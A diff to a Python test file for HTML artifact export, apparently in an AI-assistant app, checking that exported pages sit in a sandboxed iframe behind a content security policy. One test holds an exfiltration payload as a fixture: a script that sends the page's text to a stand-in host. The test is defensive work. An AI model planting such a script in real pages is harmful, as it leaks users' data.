@@ -47,7 +47,7 @@ def sheets_artifact():
 def test_each_type_exports_in_its_own_formats():
     page = artifacts.create("Ma page", "html", "<h1>x</h1>")
     data, name, media = artifacts.export(page["id"], "html")
-    assert data == artifacts.protected_html("<h1>x</h1>").encode()
+    assert data == artifacts.standalone_html("<h1>x</h1>").encode()
     assert name == "Ma-page.html" and media.startswith("text/html")
     note = artifacts.create("Notes", "markdown", "# t")
     assert artifacts.export(note["id"], "md")[1] == "Notes.md"
@@ -180,7 +180,7 @@ def test_what_would_be_sent_is_checked_before_anything_is_asked():
     made = artifacts.create("Page", "html", "<h1>ok</h1>")
     art, name, media, text = itg.artifact_share_content(made["id"], 1)
     assert (name, media) == ("Page.html", "text/html")
-    assert text == artifacts.protected_html("<h1>ok</h1>")
+    assert text == artifacts.standalone_html("<h1>ok</h1>")
     for version in (None, 0, "1", True, 9):
         with pytest.raises(ValueError):
             itg.artifact_share_content(made["id"], version)
@@ -302,14 +302,35 @@ def test_the_policy_is_the_same_text_as_the_screen_uses():
     assert match.group(1) == artifacts.ARTIFACT_CSP
 
 
-def test_an_exported_page_carries_the_policy_before_anything_of_its_own():
-    evil = '<img src="http://x.invalid/leak"><script>fetch("http://x.invalid")</script>'
+def test_an_exported_page_is_a_sandboxed_frame_with_the_page_escaped_inside():
+    evil = (
+        '<img src="http://x.invalid/leak"><script>location="http://x.invalid/?d="'
+        "+document.body.innerText</script>"
+    )
     made = artifacts.create("Piege", "html", evil)
     data, _, _ = artifacts.export(made["id"], "html")
     text = data.decode("utf-8")
-    assert text.startswith('<!doctype html><meta http-equiv="Content-Security-Policy"')
-    assert text.index("Content-Security-Policy") < text.index("<img")
-    assert "default-src 'none'" in text and text.endswith(evil)
+    # The wrapper has its own policy first, then one frame and nothing else.
+    start = '<!doctype html><meta charset="utf-8">'
+    assert text.startswith(start + '<meta http-equiv="Content-Security-Policy"')
+    assert 'sandbox="allow-scripts"' in text
+    for forbidden in (
+        "allow-top-navigation",
+        "allow-same-origin",
+        "allow-forms",
+        "allow-popups",
+    ):
+        assert forbidden not in text
+    # The page only shows up escaped, inside srcdoc: no raw tag of its own outside.
+    assert evil not in text and "<script>" not in text and "<img" not in text
+    import html as htmllib
+
+    srcdoc = text.split('srcdoc="', 1)[1].rsplit('"></iframe>', 1)[0]
+    inside = htmllib.unescape(srcdoc)
+    assert inside == artifacts.protected_html(evil)
+    assert inside.startswith(
+        '<!doctype html><meta http-equiv="Content-Security-Policy"'
+    )
 
 
 def test_a_page_goes_to_drive_with_the_same_policy(monkeypatch):
@@ -317,7 +338,7 @@ def test_a_page_goes_to_drive_with_the_same_policy(monkeypatch):
     made = artifacts.create("Page", "html", "<h1>ok</h1>")
     prompt = itg.artifact_share_prompt(made["id"], 1)
     job = json.loads(prompt.partition("\n\n")[2])
-    assert job["content"] == artifacts.protected_html("<h1>ok</h1>")
+    assert job["content"] == artifacts.standalone_html("<h1>ok</h1>")
 
 
 @pytest.mark.parametrize(
